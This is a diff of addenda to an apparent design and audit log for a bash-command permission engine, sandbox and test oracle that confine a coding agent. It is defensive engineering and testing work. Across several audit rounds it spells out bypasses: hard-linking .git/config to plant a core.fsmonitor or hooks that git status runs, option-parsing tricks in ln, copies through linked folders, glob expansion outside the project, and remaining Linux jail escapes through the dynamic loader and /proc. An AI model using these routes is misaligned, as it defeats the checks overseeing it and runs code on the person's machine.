+  `--test`). The code written in the line is asked about, and so is the
+  code it feeds.
+- N3: `TZ`, `LANG` and `LC_*` take only a plain value: no `/`, no `..`, no
+  leading `:`, nothing computed. A shell variable a line assigns without a
+  command is lower case, or one of the list with a plain value.
+- N4: `-c` and `--check` of `md5sum`, `shasum` and `sha256sum` are
+  dangerous options (an indirect read of the files a list names). The
+  other options of the schema that read a list of paths (`--files0-from`,
+  `--from-file`) were already dangerous, and git's `--pathspec-from-file`
+  is in no list, so it asks.
+- A symbolic link with a relative target is understood when the target
+  resolves, from the folder the link is created in, to an existing path
+  inside the project and not under a `.git`; otherwise it asks, as before.
+
+**The oracle sees what bash hides (O1).** A refusal of the sandbox (an
+execution out of the shims by an absolute path, `command -p` or `exec`; a
+write out of the temporary folder) carries a tag naming the run
+(`(with message ...)` in the profile) and is read from the system's
+unified log (`log stream`), never from bash's error output; a refusal is a
+divergence. A test runs the five lines of the re-audit's table against a
+fake engine that judges them as `ls`: the oracle reports each one. Lines
+with a condition or a loop run twice, every shim succeeding then failing:
+inclusion is checked on each run, equality on their union; a branch a
+builtin decides is counted as checked by inclusion only. A test gives the
+oracle a fake engine that judged one branch of an `if`: the other branch's
+execution is reported. `SUBROSA_ORACLE_BASH` runs another bash; this
+machine has no bash 5, a limit. The generated lines run only under
+`sandbox-exec`, writes forbidden out of the temporary project.
+
+**Result.** The oracle, generator version 2: 3,240 lines, 1,619 allowed
+(737 with no condition or loop, 849 with both branches forced and equal,
+33 by inclusion only), 4,091 executions; 0 refusals seen, 0 divergence, 0
+write out of the project, 0 under `.git`. With the seed 20261102: 1,597
+allowed (750, 816 and 31), 4,017 executions, 0 of each. The gate: the 300 commands and a
+bash section of 124 (the audits' defects and their variants, N1 to N4
+included, 20 plain lines, and, counted apart, 10 lines out of the grammar
+but harmless such as `echo ${#x}` or `let x=1`, all asked, in neither the
+dangerous refused nor the needless asks): 189 benign, 225 dangerous; no
+false allow with or without the jail, 0 of 84 evasions; 6 needless asks
+under the jail (3.2 %). `ln -s ../shared src/shared` stays among them: the
+corpus project has no `shared`, so the target does not resolve.
+
+## Addendum 2026-11-03: a file has as many names as the disk gives it
+
+The third audit (7.5/10 raw, 5.5/10 kept) found everything it had reported
+corrected, and one high false allow of the same family for the third time:
+`ln .git/config cfg`, then `printf ... >> cfg`, then `git status` runs a
+`core.fsmonitor`. A hard link gives a file another name, and the engine
+compared names. The correction is on facts read on the disk, in three
+points, each tested alone:
+
+1. **Making a hard link writes its source.** `ln` without `-s`, and `cp -l`
+   / `--link` (`cp -al` included), give their source operands the role of
+   a write: `.git` is protected and a source out of the project is an
+   `external_directory` question. The other tools that make hard links
+   (`link`, `rsync --link-dest`) are in no schema, so they ask. Moving a
+   file out of `.git` (`mv .git/config x`) was already a change of an entry
+   under `.git`, asked; it is tested now.
+2. **A write to a file with another name on disk asks** (`hard_linked`): an
+   existing file that is not a folder, with more than one link
+   (`nlink > 1`, read on the path the write lands on, the final file
+   itself), whatever its other names are. A link made before the run is
+   caught too.
+3. **No comparison of identities with the files under `.git`.** It would
+   add nothing to 2: a file under `.git` that has another name has
+   `nlink > 1`, and is asked whatever the name the write uses; a file with
+   one name is under `.git` only by that name, which the rules already
+   protect. Walking every `.git` (its objects may number in the
+   thousands) on each decision would cost for no case 2 misses.
+
+**`.gitattributes`.** `* filter=x` and `* diff=x` stay allowed: they name a
+driver that runs only if the configuration defines it, and every way to
+define one asks (`git config` with a value, which no default allows;
+`.git/config`, protected and now protected by fact; `~/.gitconfig` and
+`$XDG_CONFIG_HOME`, out of the project; `-c` and every `GIT_*` variable).
+
+**In depth, not a boundary: `core.fsmonitor=false`** is forced with
+`safe.bareRepository=explicit` (`code::git_env`). It is the one key a
+read-only command (`status`, `diff`) runs, with no use for the agent. It
+bounds nothing: `-c` overrides it (and asks), and a repository's hooks
+still run. `core.hooksPath=/dev/null` is not forced: it would change how
+the project's own commits run (its pre-commit checks). Instead what runs
+hooks is the repository's code, like `make` or `npm`: `git commit`,
+`checkout` and `switch` are allowed only under the jail and asked without
+it; `merge`, `rebase`, `am`, `cherry-pick`, `revert`, `push`, `pull`,
+`worktree add` and `gc` are in no schema and ask everywhere. A hook the
+agent writes in a project's `core.hooksPath` (`.husky/pre-commit`) is a
+file of the project; the `git commit` that runs it asks without the jail.
+Under the jail, an allowed program can still write `.git` itself until lot
+C2.5 keeps it read-only: the forced key is in depth only.
+
+**A here-document ends only on its delimiter alone.** The oracle found that
+tree-sitter ends a here-document on a line `EOF; ls`, where bash does not;
+the grammar now asks when the delimiter's line holds anything else.
+
+**The oracle tries one issue per program.** A shim exits with the status
+the oracle writes for its own words. A line with a condition or a loop
+runs once per path of its decision tree: from every program succeeding,
+each program that ran is flipped in turn, along every path taken, which
+reaches what the `2^n` combinations would (a program's status matters
+only where it runs) in fewer runs, 64 at most per line. A program judged
+and run on no path is a divergence, unless a builtin decides its branch,
+which the shims cannot force: such a line is counted as checked by
+inclusion only, with its reason. The audit's two mixed paths are tests
+with a fake engine. The three audit tests of this round (`defect4_*`,
+`audit4_*`) pass on the engine.
+
+**Result.** The oracle, generator version 3 (the audit's mixed paths
+added): 3,240 lines, 1,590 allowed (707 with no condition or loop, 856
+with every path run and equal, 27 by inclusion only: 20 where a builtin's
+status decides the branch, such as `echo hi > f || sort f`, whose second
+command never runs; 5 after `exec`, which ends the shell; one loop over
+words; one `read` loop), 25,170 executions; 0 refusals seen, 0
+divergence, 0 write out of the project, 0 under `.git`; 241 s alone, 395
+s beside the rest of the suite (a bash stalled by that load is run once
+more before it counts). With the seed 20261102: 1,583 allowed (682, 868
+and 33 by inclusion only, for the same reasons), 26,127 executions, 0 of
+each. The
+gate: the 300 commands and a bash section of 144 (hard links in every
+form, a file moved out of `.git`, a driver defined in the configuration,
+the hooks, and the `.gitattributes` and `.husky` lines with their
+decision), 192 benign and 242 dangerous: no false allow with or without
+the jail, 0 of 84 evasions; 5 needless asks under the jail (2.6 %), the
+ratchet set to that measured value. `ln -s ../shared src/shared` is
+understood now that the corpus project has the `shared` folder a real one
+using that link would.
+
+## Addendum 2026-11-04: one reader of options for links too, and the files a copy replaces
+
+The fourth audit (7.5/10 raw, 5.5/10 kept) found H1 closed on macOS and
+two ways around it on Linux and Windows, where `ln` is GNU's and Windows
+has no jail.
+
+**K1: the kind of a link came from a second reader of options.**
+`creates_symbolic_link` looked for an `s` in any option word, so `ln -Ss
+A B` (GNU: `-S s`, a backup suffix) was read as symbolic, and a hard link
+of an absolute `.git/config` was allowed. The cause is F5's: two readers
+of options. The kind of a link is now read from the schema's one reading
+(`Reading::link`), which reads a cluster letter by letter and stops at an
+option that takes a value (`-S`, `-t`); in doubt a link is hard and its
+source written. `creates_symbolic_link` and `creates_hard_link` are gone,
+the links' targets and folders are read from the same reading (`-tX`,
+`-SX` included), a hard link's absolute source is a path written, and
+sed's and awk's scripts and sed's `-i` come from that reading too. A test
+fails if `decide.rs` reads a word's leading `-` where no line says it is
+not an option reading, or if the old readers come back.
+
+**K2: the check of a file's other names looked at the path named.** A
+copy into a folder (`cp x dir/`, `cp -R`) writes `dir/<name>`, which no
+word names, through a hard link to a file out of the project or to
+`.git/config`. A copy into a folder is now judged on every existing file
+it replaces: `dest/<name>` for each source, and for a recursive copy each
+file of the source tree at its place under the destination, under both
+readings of a trailing `/` (BSD's "the contents", GNU's "the folder
+itself"). Each is judged as a write (a link out of the project, `.git`,
+another name on disk). A destination given by an option, a source not on
+the disk or not known now (`copy_unknown`), or more than 1,000 files
+(`copy_too_large`) is asked. `mv` into a folder renames the entry and
+writes through no link; `install`, `rsync`, `tar`, `cpio`, `pax` and
+`link` are in no schema and ask.
+
+**`core.hooksPath` stays the person's.** It is not forced: forcing it
+would turn off the project's own hooks (its pre-commit checks). A
+`git status` the rules allow runs a hook already in the person's
+repository (`post-index-change`): that hook is the person's own code, as
+when they run `git status` themselves. The danger was a hook the agent
+plants, which K1 and K2 allowed through `.git/config`; both are closed.
+Under the jail, writing `.git` stays open to an allowed program until lot
+C2.5.
+
+**The oracle.** A program called more than once (a loop) is given, in
+turn, an issue on its second call different from its first (the shims
+take a sequence of statuses per program). A line whose paths are not all
+run within the ceiling (256 runs) is counted as partly covered, with the
+paths left, never as covered. Two invariants hold for every line: the
+project is saved once and restored before every run (each path, each
+second try), so every run starts from the same project; and the files out
+of the project and under any `.git` are compared before and after every
+run, so a write by any run is seen and named with its issues (a test runs
+a line that writes out of the project only on a later path, and that would
+run `cat` if a path saw an earlier one's file). A line that stalls is
+tried again on that project, and what both tries ran is judged. The lines
+are shared between two worlds running at once.
+
+**Result.** The oracle: 3,240 lines, 1,590 allowed (707 with no condition
+or loop, 856 with every path run, 27 by inclusion only for the reasons of
+the fifth addendum, 0 partly covered, 0 second tries), 29,599 executions;
+0 refusals seen, 0 divergence, 0 write out of the project, 0 under `.git`;
+246 s alone with its other tests, two workers, on a machine loaded by
+another compilation. With the seed 20261102: 1,583 allowed (682, 868, 33
+by inclusion only, 0 partly covered), 31,256 executions, 0 of each, 191 s.
+The gate: the 300 commands and a bash section of
+152 (the `-S` and `-t` values, a copy into a folder holding real hard
+links, one out of the project and one of `.git/config`): 192 benign and
+250 dangerous, no false allow with or without the jail, 0 of 84 evasions,
+5 needless asks under the jail (2.6 %).
+
+## Addendum 2026-11-05: the folders a copy goes through, and the oracle under two bashes
+
+The fifth audit (8/10) found the P3 gate met: no false allow with a real
+effect, K1 and K2 closed. This pass closes its reservations, weakening
+nothing.
+
+**A1: a folder on a copy's way.** `cp -R patch/pkg tree/`, `tree/pkg`
+being a link to a folder out of the project, was allowed: the copy was
+judged only on the files that already existed under the destination. Now
+every path a copy writes in its destination folder, existing or not (the
+folder of the source's name, every file and folder of the tree), is
+judged as a write: a folder on the way that is a link out of the project
+is asked about.
+
+**An escape bash does not know.** `$'a\ b'` is `a\ b` for bash 3.2 and
+bash 5 alike (an unknown escape keeps its backslash, measured); the
+engine read it as `a b`. Only the escapes both read the same way are
+decoded (`\n`, `\t`, `\\`, `\'`, `\"`); any other is not understood.
+
+**The oracle.**
+- A line left partly covered (paths past the ceiling) fails the oracle;
+  the generator leaves none.
+- What a try that stalls writes, `.git` included, is read before the
+  project is put back for the second try.
+- A program in a loop is given every sequence of issues over its first
+  three calls (`000` to `111`), within the ceiling.
+- `SUBROSA_ORACLE_BASH=/opt/homebrew/bin/bash` runs the lines with bash
+  5.3 (installed with Homebrew for this pass), the oracle resolving the
+  path the sandbox checks.
+
+**Result.** Generator version 4. Under bash 3.2 and bash 5.3, on the fixed
+seed and on 20261102: 0 divergence, 0 refusal, 0 write out of the
+project or under `.git`, 0 line partly covered. Fixed seed: 1,613 lines
+allowed of 3,240 (707 with no condition or loop, 879 with every path
+run, 27 by inclusion only), 29,928 executions under either bash; seed
+20261102: 1,574 allowed (682, 859, 33), 31,056 executions under bash 3.2
+and 31,058 under bash 5.3. Each run took 331 s to 640 s on a machine
+shared with other compilations, 211 s alone earlier in the day: past five
+minutes under load, kept so rather than covering less. No
+construction the engine allows is read differently by the two bashes on
+these lines; the one difference found by reading (`$'\ '`) asks now.
+
+**What remains unverified for Git Bash on Windows.** The oracle needs
+`sandbox-exec` and the unified log, which are macOS's: it does not run on
+Windows. Git Bash's bash 5 is the same program as the one measured here,
+but its path translation (`/c/...` for `C:\...`, `cygpath`), its MSYS
+handling of arguments passed to native programs, and GNU `ln` and `cp`
+there are judged from their documentation, not run. On Windows the rules
+are the only layer (no jail) and fail closed when they cannot answer.
+
+**The jail and `.git` (C2.5), the most serious remaining risk.** Under
+the jail, a program the rules allow (`python3 x.py`, `make`, a test)
+runs its own code and may write anywhere the jail grants, `.git`
+included: `.git/hooks/*` or `.git/config`. A hook so planted, or one the
+person already had, then runs at the next `git status` or `git commit`,
+the agent's or the person's, the person's editor polling `git status`
+included, and possibly out of the jail. The rules cannot see what a
+program does with its own code; only the jail can refuse it. Lot C2.5
+("`.git` read-only in Sandboxed") closes this; until it ships, the jail
+does not protect `.git`. This lot does not treat it.
+
+## Addendum 2026-11-05: `.*` as the runtime's bash reads it, and an oracle in two sizes
+
+The sixth audit (8.5/10 raw, 6/10 kept) found the P3 gate down again on
+one high finding, L1: under bash 3.2, the bash the runtime starts on
+macOS (the first `bash` on the `PATH`, `/bin/bash`), `.*` gives `.` and
+`..`; bash 5.2 and later leave them out (`globskipdots`, on by
+default). The engine expanded globs as bash 5 does, so `grep -rn TODO .*`
+read the folder above the project, `~` itself for a project at the top
+of the home folder, without a question.
+
+**The union of both bashes.** A glob segment written with its leading dot
+now gives `.` and `..` too, as bash 3.2 does; they are then judged as any
+path (`..` at the project's root is out of it, an `external_directory`
+question). The rules never know for sure which bash runs a line (the
+runtime takes the first on the `PATH`, Git Bash ships bash 5, a person
+may have installed one), so they judge the larger set: what either would
+give. The oracle, which knows the bash it runs (it asks it: `shopt -q
+globskipdots`), expects exactly that bash's words.
+
+**The oracle's generator** gains a family for each known difference
+between bash 3.2 and bash 5, in every generated set: `.*`, `x/.*`,
+`.?*`, `..*`, `* .*`, `globskipdots` set and unset, `patsub_replacement`
+(`${x/a/&}`), `nocasematch`, `nocaseglob`. Run under both bashes.
+
+**Loops past three calls.** Besides every sequence over the first three
+calls, a looping program sees its issue change at the fourth and at the
+fifth call (`0001`, `00001`, and the other way).
+
+The generator now lives in `rules/oracle_lines.rs`, the runs and their
+checks in `rules/oracle_tests.rs`.
+
+**Two sizes of oracle.**
+- The fast oracle runs on every `cargo test`: a fixed sample of about 300
+  lines (the bash-version family, the audits' lines, every thirteenth line
+  of the fixed seed) under every bash on the machine at once, the real
+  bash under the real confinement, in under a minute. A test injects a
+  divergence (the last word of every judged run dropped) and requires the
+  sample to report it.
+- The full oracle is ignored by default and run by hand: `SUBROSA_ORACLE_BASH=/bin/bash
+  cargo test --features code-cli --lib code::rules::oracle_tests -- --ignored`,
+  again with `SUBROSA_ORACLE_BASH=/opt/homebrew/bin/bash`, and with
+  `SUBROSA_ORACLE_SEED=20261102` for the second seed. A weekly lane
+  (`code-rules-oracle.yml`, and on demand) runs it on Linux.
+
+**On Linux** there is no `sandbox-exec` and no unified log. The lines run
+under bubblewrap (`bwrap`): the whole system read-only but the disposable
+root, no network, their own processes; a generated line never runs
+without it (the oracle skips on a machine that has neither confinement).
+Refusals are not observed there: what the Linux lane checks is what bash
+executed against what the engine judged, and the disposable root's disk
+(out of the project, under `.git`) before and after every run. An
+execution out of the shims that writes nothing is seen only on macOS. The
+lane is on Linux only because the repository is private and macOS
+minutes cost ten times as much; bash 3.2 is covered by the fast oracle on
+every local `cargo test` and by the commands above. The lane has not run
+yet: its first dispatch will tell whether the crate builds there within
+its thirty minutes.
+
+**Figures.** Gate: 300 commands and 157 of bash semantics (L1's four
+lines added), 0 false allow, 5 needless asks (2.6 %) under the jail; 84
+evasions, 0 allowed. Fast oracle: 303 lines, 127 allowed under bash 3.2
+and 129 under bash 5.3 (the two read `.*` apart), 0 divergence, 0 refusal,
+38 s with both bashes at once alone and 55 s inside the whole `cargo
+test`.
+Full oracle, 3,256 lines a run (generator v5), under bash 3.2 and bash
+5.3 on the fixed seed and on `20261102`: 1,621, 1,623, 1,582 and 1,584
+lines allowed, about 30,000 executions each, 0 divergence, 0 refusal, 0
+write out of the project or under `.git`, 173 s to 265 s a run. Each of
+the pass's five guards (`.` and `..` in the expansion, the union of both
+bashes, the generator's family, a loop's fifth call, the fast sample
+catching an injected divergence) fails its test on the first run when
+removed from a copy.
+
+## Addendum 2026-11-06: the Linux oracle's tripwires
+
+The seventh audit (9/10) found the P3 gate holding and nothing blocking it.
+This pass closes what it left for a 10.
+
+**On Linux, no system program runs.** Under `bwrap` the whole system was
+read-only but executable: a line running `/usr/bin/id` or `command -p id`
+ran it, and the oracle saw only its writes. Now every folder of programs
+(`/bin`, `/sbin`, `/usr/bin`, `/usr/sbin`, `/usr/local/bin`,
+`/usr/local/sbin`, the games folders; a link such as `/bin` on a merged
+`/usr` is covered through its target) is covered by a tree of the same
+names, each a link to a tripwire, and bash, `sh`, `env`, `nice` and `nohup`
+are bound back over an empty file of their name. The tripwire writes the
+path and arguments it was run with to the world's `trips` folder, nothing
+else, and exits 127; the oracle reads every trip after the run, whatever
+the line did to bash's error output. `/opt`, `/snap`, the `libexec`
+folders, `/usr/lib/git-core`, `/home` and `/root` are hidden under an empty
+tmpfs, never when they hold the world or a program kept. The tripwire lives
+out of the world's folder, read-only to the line. On both systems, bash
+exiting 126 or 127 is a divergence, so a missing program is seen even when
+the line silences what bash says (`rules/oracle_jail.rs`).
+
+**Not verified, and not covered.** No Linux machine ran this: it is written
+against bubblewrap's documented behaviour (sources resolved in the old
+root, so a kept program is bound back from the real file; a bind over an
+empty file that already exists in a read-only tree). What is tested on
+macOS: the plan and the arguments built from a fake system (a merged
+`/usr`, `sh` as a link to `dash`, a folder holding the world never
+hidden), the tripwire run by its own path under the macOS sandbox, and the
+status rule. A program under a library folder (`/usr/lib/...`, which bash
+needs) still runs when a line names its path; only its writes are seen.
+
+**Mutations** now fail when a pattern is not found exactly once, before
+anything is mutated, and count a guard proven only when its very test is
+reported failed: B3 had aimed at a file the generator had left, and its
+first proof was stale. The eleven mutations of passes 8 and 9 were run
+again on the final commit.
+
+**The CI lane** checks out without persisting its credentials
+(`persist-credentials: false`). The repository is private again since
+2026-11-05, so the lane stays on Linux, weekly and on demand.
+
+**Remaining step:** the lane's first run. `workflow_dispatch` needs the file
+on the default branch: the coordinator starts it by hand once this lot is
+merged into `main`, and its first run will tell whether the crate builds
+within thirty minutes and whether the jail behaves as written.
+
+## Addendum 2026-11-06: nothing writable under the jail but the world, and the lane's witness
+
+The eighth audit (9.5/10) found the P3 gate holding, and one finding, J2:
+the folders the ninth addendum hid (`/opt`, `/home`, `/root`...) were
+empty tmpfs, writable, as is `/dev` (bubblewrap's own tmpfs, `/dev/shm`
+included). A write there succeeded and vanished with the sandbox, never
+seen by the snapshot of the disposable root.
+
+**The world's folder is the only place a line can write.** A hidden folder
+is now an empty folder of the jail bound read-only over it (not a tmpfs),
+`/dev/shm` gets the same, and `/dev` is remounted read-only after
+bubblewrap built it (writing to a device such as `/dev/null` is not a
+write to the folder, so `2>/dev/null` still works). A test reads the
+arguments as bubblewrap does and fails on any `--tmpfs` or `--dev-bind`, on
+a `--bind` other than the world's, and on `/dev` or `/dev/shm` left
+writable.
+
+**Limits of the Linux jail, and why they are acceptable.** Three ways
+remain for a line to run a program the tripwires do not see:
+- a program under a library folder (`/usr/lib/...`, which bash needs);
+- the dynamic loader (`/lib64/ld-linux-x86-64.so.2 <file>`), which runs
+  any readable executable, the tripwires notwithstanding;
+- `/proc/<pid>/exe`, which points at the file a process runs whatever the
+  mounts: `/proc/1/exe` is `bwrap` itself, outside the jail's view.
+
+They are acceptable because the jail only checks the engine, and the
+engine never allows those lines: it asks for any program named by an
+absolute path outside the system folders, and for any word computed when
+the line runs (`pass8_tests::the_linux_jails_limits_are_never_allowed`
+holds it to that, with and without the jail). And the macOS lane sees
+all three, since the sandbox
+refuses every execution but bash, the shims and the wrappers and reads its
+refusals from the unified log. The Linux lane adds bash 5 and Linux's own
+behaviour; it does not replace the macOS lane.
+
+**The workflow's comment saying the repository is private stays:** it is
+(checked again on 2026-11-06).
+
+**The witness of the first Linux run.** `code-rules-oracle.yml` gains a
+mode, `witness: true` on `workflow_dispatch`, that runs one ignored test
+under `bwrap` instead of the oracle: a fake engine allows
+`/usr/bin/id -u 2>/dev/null; true`, then `command -p id -u 2>/dev/null;
+true`, judging no program in either, as a false allow would. Each line
+silences bash and ends well, so only a tripwire can see it, and each must
+give exactly one divergence, the trip naming `id` and `-u`, and no write.
+With `SUBROSA_ORACLE_WITNESS=1` the test fails on a machine without
+`bwrap`; without it, the test is skipped there. It has not run: on macOS
+it is skipped. The weekly run runs the witness too, before the full
+oracle and in the same job (seconds, on the same build): a 0 divergence
+proves nothing if the tripwires have stopped seeing.
+
+**Remaining steps:** after the merge into `main`, the coordinator runs the
+lane by hand in both modes, the witness first. Until then, the Linux jail
+is written, tested as a plan on macOS, and not seen working.
+
+**Mutations.** J2's three guards (a hidden folder read-only, `/dev/shm`
+read-only, `/dev` remounted read-only) each fail the new test on the first
+run when removed from a copy, along with the eleven of passes 8 and 9,
+run again on the final commit.
